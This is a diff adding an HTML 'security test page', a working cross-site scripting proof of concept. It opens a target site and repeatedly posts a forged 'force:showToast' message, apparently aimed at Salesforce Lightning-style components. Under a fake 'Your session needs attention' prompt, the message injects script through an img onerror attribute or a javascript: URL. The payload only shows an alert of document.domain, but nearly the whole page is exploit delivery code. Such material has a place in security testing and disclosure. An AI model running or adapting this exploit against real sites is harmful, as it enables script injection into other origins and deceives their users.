@@ -1,0 +1,29 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>postMessage origin check test</title>
+<h1>postMessage origin check test</h1>
+<p>Security test page. It opens the page named in the fragment and posts one message to it. The only script it carries is an alert of document.domain. This page's origin: <b id="o"></b></p>
+<button id="go">Open</button>
+<p id="s"></p>
+<script>
+// usage: sender.html?v=1#https://target.example/path   v=1: element attribute route, v=2: javascript: URL route
+document.getElementById("o").textContent = location.origin;
+var T = location.hash.slice(1), v = new URLSearchParams(location.search).get("v") || "1";
+var A = v === "2"
+  ? {isEvent: true, descriptor: "markup://force:downloadFile", componentName: "force:downloadFile",
+     attributes: {url: "javascript:opener.alert(opener.document.domain)"}}
+  : {isEvent: true, descriptor: "markup://siteforce:setSEOProperties", componentName: "siteforce:setSEOProperties",
+     attributes: {tags: {img: [{src: "x", onerror: "alert(document.domain)"}]}}};
+var P = {event: "force:showToast", arguments: {message: "Your session needs attention.", mode: "sticky", duration: 600000,
+  messageTemplate: "Your session needs attention. Please {0}",
+  messageTemplateData: [{label: "continue", executionComponent: A}]}};
+document.getElementById("go").onclick = function () {
+  if (!/^https:\/\//.test(T)) return;
+  var w = window.open(T, "_blank"), n = 0, to = new URL(T).origin;
+  var t = setInterval(function () {
+    if (!w || ++n > 12) { clearInterval(t); return; }
+    try { w.postMessage(JSON.stringify(P), to); document.getElementById("s").textContent = "posts sent: " + n; } catch (e) {}
+  }, 2500);
+};
+</script>
